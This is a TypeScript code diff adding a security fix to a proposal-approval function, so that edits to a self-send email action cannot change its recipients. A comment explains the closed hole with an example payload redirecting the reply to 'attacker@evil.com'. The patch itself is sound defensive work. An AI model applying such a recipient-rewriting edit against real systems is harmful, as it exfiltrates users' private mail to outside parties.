@@ -129,6 +129,48 @@ export async function decideProposal(
     if (schemaError) return err(schemaError);
   }
 
+  // fs-3 (BLOCKING security fix): RE-PIN the send recipient. For a self-send
+  // action the recipient is composed server-side from the owner's OWN mailbox
+  // (insights.controller draft path) and is NEVER client-editable. The EDIT path
+  // otherwise stores `editedPayload` verbatim, and resume/act read `payload.to[0]`
+  // straight off it, so an authed client (or the agent-native path) could EDIT
+  // `to: ["attacker@evil.com"]` and exfiltrate the derived reply to an arbitrary
+  // external address. The API is the trust boundary (the SPA-only self-send
+  // invariant is not enough). We therefore restrict the editable surface for a
+  // recipient-pinned action to {subject, body}: any client-supplied to/cc/bcc is
+  // IGNORED and the recipient is taken from the stored server-composed
+  // draftPayload. We need the draftPayload to merge over, so read it here (only
+  // for the recipient-pinned actions; other action types are untouched). Defense
+  // in depth: connector-act-port also resolves the executing mailbox itself.
+  let pinnedEditedPayload: unknown = input.editedPayload;
+  if (input.decision === "EDIT" && isRecipientPinnedAction(current.actionType)) {
+    let storedDraft: { draftPayload: unknown } | null;
+    try {
+      storedDraft = await prisma.proposedAction.findFirst({
+        where: { id: input.proposedActionId, workspaceId: input.workspaceId },
+        select: { draftPayload: true },
+      });
+    } catch (e) {
+      return err({
+        code: RUNTIME_ERROR_PROPOSAL_NOT_FOUND,
+        message: "Failed to read the proposal draft for recipient pinning.",
+        statusHint: 500,
+        details: { error: e instanceof Error ? e.message : String(e) },
+      });
+    }
+    if (!storedDraft) {
+      return err({
+        code: RUNTIME_ERROR_CROSS_WORKSPACE_DENIED,
+        message: "No such proposal in this workspace.",
+        statusHint: 404,
+      });
+    }
+    pinnedEditedPayload = mergeRecipientPinnedEdit(
+      storedDraft.draftPayload,
+      input.editedPayload,
+    );
+  }
+
   // APPROVE / EDIT: CAS PENDING -> APPROVED|EDITED, stamping the approver.
   const targetState =
     input.decision === "EDIT"
@@ -144,7 +186,11 @@ export async function decideProposal(
     decidedAt: new Date(),
   };
   if (input.decision === "EDIT") {
-    data.editedPayload = (input.editedPayload ?? null) as Prisma.InputJsonValue;
+    // fs-3: persist the RECIPIENT-PINNED edited payload, not the raw client input.
+    // For a recipient-pinned action this is the {subject, body} edit merged over
+    // the server-composed draft (to/cc/bcc taken from the draft, never the client),
+    // so the foreign recipient never reaches the durable row OR the act path.
+    data.editedPayload = (pinnedEditedPayload ?? null) as Prisma.InputJsonValue;
   }
 
   let won: { count: number };
@@ -267,6 +313,46 @@ function validateEditedPayload(
       })),
     },
   };
+}
+
+/**
+ * fs-3: the action types whose send recipient is server-composed (the owner's
+ * OWN mailbox) and therefore NEVER client-editable. For these the EDIT editable
+ * surface is restricted to {subject, body}; to/cc/bcc are re-pinned from the
+ * stored draftPayload. `draft_and_send_email` is the only self-send action in
+ * MVP-0; if a future action also self-sends, add it here (or generalize to "any
+ * action whose recipient is server-resolved"). Other action types are untouched.
+ */
+function isRecipientPinnedAction(actionType: string): boolean {
+  return actionType === "draft_and_send_email";
+}
+
+/**
+ * fs-3: merge ONLY the client-editable fields (subject, body) of a
+ * recipient-pinned edit over the server-composed draft. The recipient fields
+ * (to, cc, bcc) are ALWAYS taken from the draft, never the client, so a foreign
+ * `to` in the client edit is ignored. All other draft fields are preserved.
+ */
+function mergeRecipientPinnedEdit(
+  draftPayload: unknown,
+  editedPayload: unknown,
+): Record<string, unknown> {
+  const EDITABLE_FIELDS = ["subject", "body"] as const;
+  const draft =
+    draftPayload && typeof draftPayload === "object"
+      ? (draftPayload as Record<string, unknown>)
+      : {};
+  const edit =
+    editedPayload && typeof editedPayload === "object"
+      ? (editedPayload as Record<string, unknown>)
+      : {};
+  // Start from the server-composed draft (carries the pinned to/cc/bcc), then
+  // overlay only the allowlisted editable fields the client supplied.
+  const merged: Record<string, unknown> = { ...draft };
+  for (const field of EDITABLE_FIELDS) {
+    if (field in edit) merged[field] = edit[field];
+  }
+  return merged;
 }
 
 /** REJECT path: CAS PENDING -> REJECTED; no act, no ledger row; terminal. */
